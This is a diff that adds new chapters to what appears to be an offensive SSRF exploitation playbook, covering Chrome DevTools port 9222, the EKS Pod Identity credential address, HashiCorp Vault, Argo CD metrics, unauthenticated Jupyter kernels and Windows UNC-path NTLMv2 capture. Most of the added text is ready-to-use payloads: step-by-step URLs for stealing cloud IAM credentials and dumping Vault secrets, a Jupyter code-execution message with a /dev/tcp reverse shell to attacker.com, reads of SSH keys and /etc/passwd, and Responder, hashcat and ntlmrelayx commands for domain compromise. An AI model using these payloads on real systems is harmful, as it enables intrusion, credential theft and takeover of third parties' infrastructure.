@@ -2516,11 +2516,337 @@ grep -r "axios.create" . | grep -i "baseURL"
 
 ---
 
+## Chrome DevTools Protocol (CDP) SSRF → JavaScript RCE (Port 9222)
+
+**Root cause:** When Chrome/Chromium is launched with `--remote-debugging-port=9222` (the default for Puppeteer, headless Chrome in Docker, screenshot services, and PDF generators), it exposes the Chrome DevTools Protocol (CDP) JSON API on `localhost:9222`. CDP allows listing browser tabs, navigating to arbitrary URLs, and executing JavaScript in the page context via `Runtime.evaluate`. SSRF reaching port 9222 results in full JavaScript execution in the browser sandbox — effectively RCE within the Chrome process. The browser's network stack fetches any URL the attacker specifies, including internal metadata endpoints, with the full privileges of the Chrome process user.
+
+**Bypass logic:** Port 9222 is absent from all standard SSRF filter blocklists. Screenshot/PDF services are designed to fetch external URLs — operators don't realise Chrome exposes a management API alongside the rendering engine. The CDP `/json/new?URL` endpoint opens a new tab navigating to an attacker-controlled URL; the browser then fetches that URL from within the internal network.
+
+**Attack chain:** SSRF → CDP port 9222 → `/json/new?http://169.254.169.254/...` → browser fetches IMDS URL → `Runtime.evaluate(document.body.innerText)` returns the response body → AWS/GCP/Azure credentials
+
+**Stack:** Any headless Chrome/Chromium in Docker (Puppeteer, Playwright, Rendertron, wkhtmltopdf, screenshot SaaS, invoice PDF generators); web scraping infrastructure; any service running `chromium --remote-debugging-port=9222`
+
+**Payload:**
+```
+# Step 1: Detect CDP (GET-based SSRF — no special headers needed)
+http://localhost:9222/json/version    # Returns Chrome version + webSocketDebuggerUrl
+http://localhost:9222/json            # Lists all open tabs
+http://localhost:9222/json/list       # Same as /json
+
+# Step 2: Open new browser tab navigating to internal URL
+http://localhost:9222/json/new?http://169.254.169.254/latest/meta-data/iam/security-credentials/
+# Chrome opens a new tab; the browser network stack fetches the IMDS URL internally
+
+# Step 3: Re-list tabs to get WebSocket debugger URL for the new tab
+http://localhost:9222/json
+# Find entry: {"url": "http://169.254.169.254/...", "webSocketDebuggerUrl": "ws://localhost:9222/devtools/page/PAGE_ID"}
+
+# Step 4: Connect via WebSocket + CDP to read the tab's DOM (response body)
+wscat -c ws://localhost:9222/devtools/page/PAGE_ID
+→ {"id":1,"method":"Runtime.evaluate","params":{"expression":"document.body.innerText"}}
+# Returns: full text of the IMDS response (role name on first request)
+
+# Step 5: Fetch full credentials (second request)
+http://localhost:9222/json/new?http://169.254.169.254/latest/meta-data/iam/security-credentials/ROLE-NAME
+# Repeat Step 3-4 → AccessKeyId + SecretAccessKey + Token
+
+# Additional exploitation via CDP:
+http://localhost:9222/json/new?file:///etc/passwd    # File read (if --allow-file-access flag set)
+http://localhost:9222/json/new?http://kubernetes.default.svc/api/v1/secrets   # K8s secrets
+http://localhost:9222/json/new?http://127.0.0.1:8200/v1/sys/health            # Vault presence
+
+# Probe alternate CDP ports (some launchers use different ports):
+http://localhost:9223/json/version
+http://localhost:9224/json/version
+http://localhost:9229/json/version   # Node.js inspector (separate but similar)
+```
+
+**Source:** Chrome DevTools Protocol documentation, multiple HackerOne reports on screenshot service SSRF → CDP chains, Brute Logic CDP SSRF research
+
+---
+
+## AWS EKS Pod Identity Agent SSRF (169.254.170.23)
+
+**Root cause:** AWS EKS Pod Identity is the successor to IAM Roles for Service Accounts (IRSA). Instead of exchanging a Kubernetes service account JWT with the AWS STS API, Pod Identity provides IAM credentials directly from a local agent running on each EKS node. When a pod has a Pod Identity association, the EKS Pod Identity Agent serves temporary IAM credentials at `http://169.254.170.23/v1/credentials` — a third distinct link-local address for cloud credential delivery, completely separate from EC2 IMDS (`169.254.169.254`) and ECS task metadata (`169.254.170.2`). The agent requires no authentication from within the pod.
+
+**Bypass logic:** SSRF filters blocking `169.254.169.254` (EC2 IMDS) and `169.254.170.2` (ECS) do not block `169.254.170.23`. Pod Identity reached GA in September 2023 — most security scanners, WAF rule sets, and internal blocklists have not been updated to include this third address. Unlike IRSA (which requires an STS call), Pod Identity delivers credentials via a simple unauthenticated HTTP GET, making it trivially exploitable with GET-only SSRF.
+
+**Attack chain:** SSRF in EKS-hosted app → `http://169.254.170.23/v1/credentials` → pod-associated IAM role credentials → AWS API pivot
+
+**Stack:** AWS EKS clusters ≥ 1.24 with the Amazon EKS Pod Identity Agent add-on installed; all EKS-deployed applications (Go, Python, Node.js, Java) running in pods with Pod Identity associations
+
+**Payload:**
+```
+# EKS Pod Identity Agent — primary credential endpoint (unauthenticated GET)
+http://169.254.170.23/v1/credentials
+
+# Returns JSON (same format as EC2 IMDS / ECS task metadata):
+# {
+#   "AccessKeyId": "ASIA...",
+#   "SecretAccessKey": "...",
+#   "Token": "...",
+#   "AccountId": "123456789012",
+#   "Expiration": "2026-06-02T12:00:00Z",
+#   "Type": "AWS-HMAC"
+# }
+
+# All three AWS credential delivery endpoints — probe all in EKS environments:
+http://169.254.169.254/latest/meta-data/iam/security-credentials/  # EC2 IMDS (node-level)
+http://169.254.170.2/v2/credentials/<ID>                           # ECS task metadata (NOT for EKS)
+http://169.254.170.23/v1/credentials                               # EKS Pod Identity Agent (NEW)
+
+# Distinguish environment type:
+# 169.254.169.254 responds → EC2 or EKS node (not pod-level)
+# 169.254.170.2 responds   → ECS Fargate
+# 169.254.170.23 responds  → EKS Pod Identity (pod-level association)
+# localhost:9001 responds  → AWS Lambda
+
+# IRSA path (alternative if Pod Identity not in use):
+file:///var/run/secrets/eks.amazonaws.com/serviceaccount/token
+# Then exchange via AssumeRoleWithWebIdentity:
+# https://sts.amazonaws.com/?Action=AssumeRoleWithWebIdentity&WebIdentityToken=<TOKEN>&RoleArn=...
+```
+
+**Source:** AWS EKS Pod Identity documentation (GA September 2023), AWS security blog "Introducing EKS Pod Identity", HackingThe.Cloud EKS credential research
+
+---
+
+## HashiCorp Vault API SSRF (Port 8200)
+
+**Root cause:** HashiCorp Vault, the dominant secrets manager in cloud-native environments, exposes a full REST API on port 8200. Many internal deployments bind Vault to all interfaces and rely on network segmentation. The `/v1/sys/health` endpoint is unauthenticated, confirming Vault presence. Vault tokens are routinely stored in application environment variables (`VAULT_TOKEN`) — readable via `file:///proc/self/environ` if file-scheme SSRF is available. Vault's AWS IAM auth method allows authenticating with stolen EC2/ECS/EKS IAM credentials, completing a circular escalation: SSRF → IMDS → IAM creds → Vault token → all application secrets.
+
+**Bypass logic:** Port 8200 is not in standard SSRF blocklists. Vault is treated as an "internal-only" service — operators assume network access controls are sufficient. The unauthenticated health endpoint confirms Vault is present without triggering any auth. The AWS IAM auth method specifically accepts forged STS `GetCallerIdentity` requests signed with stolen IMDS credentials, enabling authentication without knowing the Vault token.
+
+**Attack chain (token from env):** SSRF → `file:///proc/self/environ` → steal `VAULT_TOKEN` → enumerate secret engines → dump all secrets
+
+**Attack chain (IAM auth):** SSRF → IMDS (169.254.169.254) → steal IAM creds → POST `/v1/auth/aws/login` → Vault token → dump secrets
+
+**Stack:** HashiCorp Vault CE/Enterprise 1.x–1.18.x (ubiquitous in fintech, healthcare SaaS, K8s-native companies); any environment using Vault as a secret broker
+
+**Payload:**
+```
+# Step 1: Confirm Vault presence (unauthenticated)
+http://127.0.0.1:8200/v1/sys/health
+# Returns: {"initialized":true,"sealed":false,"standby":false,"performance_standby":false,...}
+# sealed=false → Vault active; sealed=true → Vault locked (no further access possible now)
+
+# Step 2: Enumerate via health endpoint variants
+http://127.0.0.1:8200/v1/sys/health?sealedcode=200&uninitcode=200   # Always returns 200
+http://127.0.0.1:8200/v1/sys/leader     # Shows HA leader
+http://127.0.0.1:8200/v1/sys/license/status  # Returns Vault edition
+
+# Step 3: Read Vault token from environment (if file:// SSRF available)
+file:///proc/self/environ        # Look for: VAULT_TOKEN=s.XXXXXXXXXXX or hvs.XXXXX
+file:///proc/1/environ           # Check parent process env too
+
+# Step 4: With token — enumerate secret engines (requires X-Vault-Token header via gopher/307)
+GET http://127.0.0.1:8200/v1/sys/mounts    → lists all secret engine mount points
+GET http://127.0.0.1:8200/v1/sys/auth      → lists all auth methods
+GET http://127.0.0.1:8200/v1/secret/       → LIST all KV v1 secret paths
+GET http://127.0.0.1:8200/v1/secret/data/  → LIST all KV v2 secret paths
+
+# Step 5: Read specific secrets
+GET http://127.0.0.1:8200/v1/secret/database   # KV v1
+GET http://127.0.0.1:8200/v1/secret/data/database  # KV v2 → {"data":{"password":"..."},...}
+GET http://127.0.0.1:8200/v1/aws/creds/role-name   # Dynamic AWS credentials
+
+# Step 6: AWS IAM auth (circular escalation — stolen IMDS creds → Vault token)
+# Use sts:GetCallerIdentity signed request as authentication material
+POST http://127.0.0.1:8200/v1/auth/aws/login
+{
+  "role": "ec2-app-role",
+  "iam_http_request_method": "POST",
+  "iam_request_url": "<base64(https://sts.amazonaws.com/)>",
+  "iam_request_body": "<base64(Action=GetCallerIdentity&Version=2011-06-15)>",
+  "iam_request_headers": "<base64(json headers including X-Vault-AWS-IAM-Server-ID)>"
+}
+# Returns: {"auth":{"client_token":"hvs.XXXX","policies":["app-policy"],...}}
+
+# High-value secret engine paths:
+# /v1/secret/          → KV secrets (passwords, API keys, connection strings)
+# /v1/database/creds/  → Dynamic ephemeral DB credentials (postgres, mysql, mongodb)
+# /v1/pki/issue/       → TLS certificate issuance (PKI CA)
+# /v1/aws/creds/       → Dynamic AWS IAM credentials
+# /v1/ssh/sign/        → SSH certificate signing (cluster-wide SSH access)
+# /v1/transit/export/  → Exportable encryption keys
+```
+
+**Source:** HashiCorp Vault REST API documentation, assetnote/blind-ssrf-chains (Consul parallel), cloud security research on Vault exposure
+
+---
+
+## Argo CD API Server SSRF (Port 8080/8083)
+
+**Root cause:** Argo CD is the leading GitOps continuous delivery platform for Kubernetes. Its API server on port 8080 requires authentication for most API endpoints. However, the Prometheus metrics exporter on port 8083 is **universally unauthenticated** and leaks the full GitOps application inventory: application names, namespaces, Git repository URLs, managed cluster API server addresses, and sync statuses — all in Prometheus metric format. In misconfigured deployments with `--disable-auth` set, the full REST API is open. The metrics endpoint alone is enough to map an organization's entire infrastructure and source code repositories.
+
+**Bypass logic:** Port 8083 is a monitoring port — operators assume Prometheus scrapers are the only clients. There is no access control on the metrics endpoint by design (Prometheus convention). SSRF reaches it trivially. The metric labels in `argocd_app_info` expose repository URLs that may contain tokens or SSH key paths (`git@github.com:org/repo.git` format reveals the org and repo names).
+
+**Attack chain (metrics only):** SSRF → Argo CD metrics port 8083 → `argocd_app_info` metrics → extract all Git repository URLs and managed K8s cluster API addresses → git recon or pivot to cluster API
+
+**Attack chain (--disable-auth):** SSRF → Argo CD API port 8080 → `/api/v1/repositories` → stored Git credentials (SSH keys, tokens) → source code access → supply chain compromise
+
+**Stack:** Argo CD 2.x–3.x (standard in GitOps-heavy K8s environments; common in fintech, startups, cloud-native enterprises)
+
+**Payload:**
+```
+# Step 1: Confirm Argo CD presence (unauthenticated)
+http://127.0.0.1:8080/healthz         # Returns "OK"
+http://127.0.0.1:8080/readyz           # Returns "OK" when ready
+
+# Step 2: Dump full GitOps inventory from unauthenticated metrics endpoint
+http://127.0.0.1:8083/metrics
+# Key metrics to extract:
+# argocd_app_info{name="...", namespace="...", repo="git@github.com:CORP/APP.git",
+#                 dest_server="https://k8s-cluster.internal:6443", ...}
+#   → reveals all source repos + managed cluster API server addresses
+# argocd_cluster_info{server="...", k8s_version="..."}
+#   → lists all K8s clusters under management
+
+# Step 3: If API auth disabled (--disable-auth flag — often set for "internal" deployments)
+GET http://127.0.0.1:8080/api/v1/applications
+# Returns all GitOps apps with target cluster URL, namespace, and git source
+
+GET http://127.0.0.1:8080/api/v1/repositories
+# Returns all registered repos — may include:
+# {"repo":"git@github.com:...","connectionState":"Successful","sshPrivateKey":"-----BEGIN..."}
+
+GET http://127.0.0.1:8080/api/v1/clusters
+# Lists all registered K8s cluster API endpoints
+
+# Step 4: Use discovered cluster API address + stolen K8s token for cluster pivot
+# GET https://DISCOVERED-CLUSTER-API:6443/api/v1/secrets → list all secrets
+
+# Additional Argo CD ports:
+http://127.0.0.1:8082/metrics    # Repo server metrics (git activity hints)
+http://127.0.0.1:7000/metrics    # ApplicationSet controller
+http://127.0.0.1:8090/metrics    # Notification controller
+
+# OOB detection (blind SSRF to confirm Argo CD presence):
+http://127.0.0.1:8083/metrics    # If response length differs from timeout → Argo CD present
+```
+
+**Source:** Argo CD architecture documentation, cloud security research on GitOps attack surfaces, security.snyk.io Argo CD misconfiguration research
+
+---
+
+## Jupyter Notebook / JupyterLab SSRF → Python RCE (Port 8888)
+
+**Root cause:** Jupyter Notebook and JupyterLab expose a REST API at their default port 8888. When launched without token authentication — the standard in Docker-based data science environments (`--NotebookApp.token='' --NotebookApp.password=''`) — the full API is accessible with no credentials. The `/api/kernels` endpoint creates Python process kernels; the kernel's WebSocket channel executes arbitrary Python code and returns stdout. SSRF reaching port 8888 = unauthenticated Python RCE on the data science node, running as the Jupyter process user.
+
+**Bypass logic:** Port 8888 is not in standard SSRF blocklists. Jupyter is commonly deployed in internal data science clusters (AWS SageMaker, Google Vertex AI workbenches, internal ML platforms) behind "internal network" access — SSRF bypasses this. The REST API is plain HTTP/JSON; no binary protocol needed. A POST to `/api/kernels` via 307 redirect chain creates a Python execution environment.
+
+**Attack chain:** SSRF → Jupyter port 8888 → POST `/api/kernels` (creates Python kernel) → WebSocket execute `__import__('os').popen('cmd').read()` → OS command output → full RCE as Jupyter user
+
+**Stack:** Jupyter Notebook 6.x, JupyterLab 3.x–4.x; AWS SageMaker notebook instances, Google Vertex AI Workbench, internal ML platforms, data science Docker images, research computing clusters
+
+**Payload:**
+```
+# Step 1: Confirm Jupyter presence (GET-based SSRF — no auth required when token disabled)
+http://127.0.0.1:8888/api/            # Returns Jupyter API version JSON
+http://127.0.0.1:8888/api/kernels     # Lists running kernel processes (check for 200 vs 401)
+http://127.0.0.1:8888/api/kernelspecs # Lists available kernel types (python3, ir, etc.)
+
+# Step 2: Check for existing kernels to reuse
+http://127.0.0.1:8888/api/kernels
+# If array is non-empty → use existing kernel ID (skip step 3)
+
+# Step 3: Create new Python kernel (POST — requires 307 redirect or gopher payload)
+POST http://127.0.0.1:8888/api/kernels
+Content-Type: application/json
+{"name": "python3"}
+# Returns: {"id": "KERNEL-UUID", "name": "python3", "last_activity": "...", "connections": 0}
+
+# Step 4: Connect via WebSocket and execute Python code
+# ws://127.0.0.1:8888/api/kernels/KERNEL-UUID/channels
+# Jupyter protocol message (JSON over WebSocket):
+{
+  "header": {"msg_id":"1","username":"","session":"1","msg_type":"execute_request","version":"5.0"},
+  "parent_header":{}, "metadata":{}, "buffers":[],
+  "content":{"code":"__import__('os').popen('id; hostname; cat /etc/passwd').read()","silent":false}
+}
+# execute_result message in reply contains stdout
+
+# Useful Python payloads via Jupyter kernel:
+# System recon:  __import__('os').popen('id; uname -a; env').read()
+# IMDS access:   __import__('urllib.request',fromlist=['urlopen']).urlopen('http://169.254.169.254/latest/meta-data/iam/security-credentials/').read()
+# File read:     open('/root/.ssh/id_rsa').read()
+# Reverse shell: __import__('os').system('bash -c "bash -i >& /dev/tcp/attacker.com/4444 0>&1"')
+
+# JupyterHub admin API (if token discoverable from env):
+file:///proc/self/environ → look for JUPYTERHUB_API_TOKEN
+http://127.0.0.1:8081/hub/api/users    # JupyterHub: list all users and their server URLs
+
+# Alternate ports used by some Jupyter deployments:
+http://localhost:8889/api/
+http://localhost:8890/api/
+http://localhost:9999/api/             # Some custom JupyterHub configs
+```
+
+**Source:** Jupyter Notebook REST API documentation, multiple HackerOne reports on internal Jupyter exposure via SSRF, data science platform security research
+
+---
+
+## SMB/UNC Path SSRF → NTLMv2 Hash Capture (Windows Targets)
+
+**Root cause:** On Windows Server, when a URL parameter contains a UNC path (`\\attacker.com\share`), the Windows OS networking stack automatically initiates an SMB connection to the specified host to resolve the path. The SMB connection includes the machine's NetNTLMv2 challenge-response authentication, which is captured by Responder or Inveigh on the attacker's server. The captured hash can be cracked offline (Hashcat) or relayed via NTLM relay attacks to authenticate to other Active Directory services — including the domain controller — without needing the plaintext password.
+
+**Bypass logic:** UNC path resolution occurs at the Windows OS layer, before any application-level URL validation. Application validators checking for `http://` scheme, blocked IP ranges, or domain allowlists do not examine UNC syntax. PDF generators (WeasyPrint on Windows, wkhtmltopdf), Office/DOCX processors, .NET HttpClient, and ASP.NET file-handling code all trigger SMB connections for UNC paths. This is entirely platform-specific — does not work on Linux/macOS targets.
+
+**Attack chain:** SSRF via UNC path → Windows server initiates SMB to attacker's Responder server → Responder captures NetNTLMv2 hash → offline Hashcat crack or NTLM relay to domain controller → Active Directory lateral movement or full domain compromise
+
+**Stack:** ASP.NET / .NET Core on IIS, Windows Server-hosted apps; Windows PDF generators (WeasyPrint on Windows, wkhtmltopdf, LibreOffice on Windows); SharePoint, Exchange; any Windows application processing user-supplied file paths or URLs
+
+**Payload:**
+```
+# UNC path SSRF payloads — Windows server initiates SMB connection to attacker
+url=\\attacker.com\share
+url=\\\\attacker.com\\share              # Double-escaped for some parsers
+url=//attacker.com/share                 # Forward slashes normalized to UNC on Windows
+url=file://attacker.com/share            # file:// with UNC-style host
+
+# URL-encoded UNC path (bypasses scheme-check filters):
+url=%5C%5Cattacker.com%5Cshare          # \\ URL-encoded
+url=%2F%2Fattacker.com%2Fshare          # // URL-encoded
+
+# Common parameter names to test on Windows/.NET apps:
+templateUrl=\\attacker.com\share
+docUrl=\\attacker.com\share
+imageUrl=\\attacker.com\share
+includeFile=\\attacker.com\share
+filePath=\\attacker.com\share
+source=\\attacker.com\share
+
+# Attack infrastructure: capture NTLMv2 hash with Responder
+sudo python3 Responder.py -I eth0 -v
+# Watch for:
+# [SMB] NTLMv2-SSP Client: <TARGET_IP>
+# [SMB] NTLMv2-SSP Username: DOMAIN\machine$ (or user account)
+# [SMB] NTLMv2-SSP Hash: DOMAIN\machine$::DOMAIN:<challenge>:<response1>:<response2>
+
+# Offline hash crack (GPU accelerated):
+hashcat -m 5600 -a 0 captured.hash /usr/share/wordlists/rockyou.txt
+
+# NTLM relay (no cracking needed — relay SMB auth to LDAP on domain controller):
+# 1. Disable SMB and HTTP in Responder.conf (conflict with relay)
+# 2. ntlmrelayx.py -t ldap://DC.corp.local --no-http-server -smb2support
+# 3. Trigger SSRF → NTLMv2 challenge relayed to DC LDAP → admin shell or domain user dump
+
+# Confirm Windows target by SSRF probing OS-specific paths:
+file:///C:/Windows/win.ini              # Returns [fonts] section if file:// works
+file:///C:/inetpub/wwwroot/web.config   # IIS config (connection strings, secrets)
+```
+
+**Source:** WeasyPrint UNC SSRF research (CVE-2023-27824), Windows NTLM authentication documentation, NTLM relay attack research (impacket ntlmrelayx), Responder tool documentation
+
+---
+
+
+
 ## Threat Model
 
-> Current patterns as of 2026-Q2. Updated 2026-06-01.
+> Current patterns as of 2026-Q2. Updated 2026-06-02.
 
-**What's being exploited in the wild (2026-05-30):**
+**What's being exploited in the wild (2026-06-02):**
 
 1. **Headless browser SSRFs** — PDF/screenshot services using Puppeteer/Chrome are the
    #1 new SSRF vector. Targets include SaaS report generators, invoice PDFs, and
@@ -2704,6 +3030,46 @@ grep -r "axios.create" . | grep -i "baseURL"
     JWTs) configured on the axios instance are leaked to the attacker-controlled destination.
     Affects axios 1.0.0–1.8.1. Grep for `axios.create` + `baseURL` in any Node.js codebase.
 
+34. **Chrome DevTools Protocol (port 9222) is the RCE entry point in headless browser services** —
+    Every screenshot/PDF service running headless Chrome exposes CDP on localhost:9222.
+    A single GET to `localhost:9222/json/new?http://169.254.169.254/...` opens a browser
+    tab that fetches internal metadata using Chrome's network stack — bypassing all
+    application-level SSRF filters. CDP is the "inner SSRF" inside screenshot SSRFs and
+    produces JavaScript execution in the browser sandbox. Port 9222 is absent from every
+    standard SSRF blocklist.
+
+35. **EKS Pod Identity Agent (169.254.170.23) is AWS's new undocumented SSRF credential target** —
+    Three distinct AWS credential endpoints now exist: 169.254.169.254 (EC2 IMDS),
+    169.254.170.2 (ECS task metadata), and 169.254.170.23 (EKS Pod Identity Agent, GA
+    September 2023). Existing SSRF filters cover at most two of the three. Pod Identity
+    returns credentials via unauthenticated GET — simpler than IRSA's STS exchange flow.
+    Any EKS-hosted bug bounty target should be probed at all three addresses.
+
+36. **HashiCorp Vault at port 8200 is the highest-density secret store — one request dumps everything** —
+    A single authenticated list + read to `/v1/secret/data/` can return every application
+    credential in an organization: database passwords, API keys, TLS certificates, and
+    dynamic cloud credentials. Vault's unauthenticated `/v1/sys/health` confirms presence;
+    the AWS IAM auth method enables a circular escalation — stolen IMDS credentials become
+    a Vault token — making Vault the final target in any cloud SSRF chain.
+
+37. **Argo CD metrics endpoint (port 8083) leaks the entire GitOps infrastructure inventory** —
+    The Prometheus metrics endpoint is universally unauthenticated and exposes all
+    `argocd_app_info` labels: Git repository URLs, managed K8s cluster API server addresses,
+    application names, and namespaces. GitOps environments using Argo CD are systematically
+    exposing their full infrastructure topology via this port.
+
+38. **Jupyter Notebook SSRF produces instant Python RCE in data science environments** —
+    Data science clusters and ML platforms (SageMaker, Vertex AI Workbench, internal GPU
+    clusters) routinely deploy Jupyter without token auth for "internal convenience." The
+    `/api/kernels` POST + WebSocket execute path creates a Python execution engine. SSRF
+    in any adjacent service → Python RCE running as the Jupyter user.
+
+39. **SMB/UNC SSRF on Windows captures NTLMv2 hashes for Active Directory lateral movement** —
+    Windows-hosted applications are systematically under-tested for UNC path SSRF. PDF
+    generators, document processors, and .NET apps all resolve UNC paths (`\\attacker.com\share`)
+    at the OS layer before application validation. Responder captures the machine's NetNTLMv2
+    hash; NTLM relay attacks against the domain controller eliminate the need to crack it.
+
 ---
 
 ## Bypass Matrix
@@ -2748,6 +3114,12 @@ grep -r "axios.create" . | grep -i "baseURL"
 | Blocks `169.254.169.254` string + link-local ranges | `http://425.510.425.510/latest/meta-data/` | Dotted decimal overflow: 425 mod 256=169, 510 mod 256=254; parser wraps octets |
 | GCP metadata requires `Metadata-Flavor: Google` header | `http://metadata.google.internal/computeMetadata/v1beta1/` | Legacy v1beta1 endpoint accepts requests without the required header |
 | Node.js axios client with baseURL set to safe host | Pass absolute URL `http://169.254.169.254/...` directly to `axios.get()` | CVE-2025-27152: absolute URL overrides baseURL; configured auth headers also leaked |
+| Headless Chrome screenshot/PDF service | `http://localhost:9222/json/new?http://169.254.169.254/...` then read DOM via CDP WebSocket | Chrome DevTools Protocol port 9222 unauthenticated; browser fetches internal URL from its own network stack |
+| AWS EKS-hosted app (Pod Identity in use) | `http://169.254.170.23/v1/credentials` | Third AWS credential endpoint — distinct from EC2 IMDS and ECS; absent from all existing blocklists |
+| HashiCorp Vault at port 8200 | Read `VAULT_TOKEN` from `file:///proc/self/environ` → `/v1/secret/data/` OR `POST /v1/auth/aws/login` with stolen IMDS creds | Vault's AWS IAM auth converts stolen IMDS creds into a Vault token; circular escalation |
+| Argo CD API server (auth required) | `http://localhost:8083/metrics` — unauthenticated Prometheus endpoint | Port 8083 universally unauthenticated; leaks all repo URLs and cluster API addresses via argocd_app_info |
+| Jupyter Notebook with no token auth | POST `http://localhost:8888/api/kernels` → WebSocket `execute_request` with Python payload | Token disabled in Docker data science images; kernel creation = unauthenticated Python RCE |
+| Windows/.NET app processing URL params | `\\attacker.com\share` or `//attacker.com/share` UNC path | Windows OS resolves UNC before app validation; triggers SMB → NTLMv2 hash capture via Responder |
 
 ---
 
@@ -2807,6 +3179,12 @@ grep -r "axios.create" . | grep -i "baseURL"
 | HTTP back-end server behind CL.TE-vulnerable front-end proxy | CL.TE request smuggling — front-end passes SSRF filter, back-end processes smuggled internal request | Access to `/admin`, internal API paths, and management endpoints that front-end WAF blocks |
 | GCP Compute Metadata v1beta1 endpoint | Legacy beta endpoint: no `Metadata-Flavor` header required | GCP service account token theft via GET-only SSRF without custom header injection |
 | Node.js services using axios 1.0–1.8.1 with `baseURL` | CVE-2025-27152: absolute URL overrides `baseURL` restriction + auth headers forwarded | SSRF to any internal host + API key / JWT credential exfiltration to attacker server |
+| Headless Chrome/Chromium at `localhost:9222` (screenshot/PDF services) | Chrome DevTools Protocol unauthenticated; `/json/new?URL` opens tab fetching any internal URL | JavaScript execution in browser sandbox + IMDS credential theft via Chrome's own network stack |
+| AWS EKS pods with Pod Identity associations (`169.254.170.23`) | EKS Pod Identity Agent serves IAM credentials via unauthenticated GET; absent from standard SSRF blocklists | Pod-level IAM role credentials → AWS API pivot; completes three-address coverage of AWS credential endpoints |
+| HashiCorp Vault at `localhost:8200` | Unauthenticated `/v1/sys/health` confirms presence; AWS IAM auth enables credential-to-token escalation | Single authenticated request dumps all org secrets: DB passwords, API keys, TLS certs, dynamic cloud credentials |
+| Argo CD metrics at `localhost:8083` | Port 8083 universally unauthenticated; exposes full GitOps app inventory in Prometheus metric labels | Git repo URL enumeration + K8s cluster API address discovery → source code access or cluster pivot |
+| Jupyter Notebook at `localhost:8888` (data science environments) | Token auth disabled in Docker data science images; `/api/kernels` POST creates Python execution environment | Unauthenticated Python RCE → file reads, IMDS access, reverse shells via Python stdlib |
+| Windows/.NET apps processing URLs (IIS, SharePoint, Exchange, .NET PDF generators) | UNC path (`\\attacker.com\share`) triggers OS-level SMB connection before app validation | NTLMv2 hash capture → offline crack or NTLM relay to domain controller → Active Directory compromise |
 
 ---
 
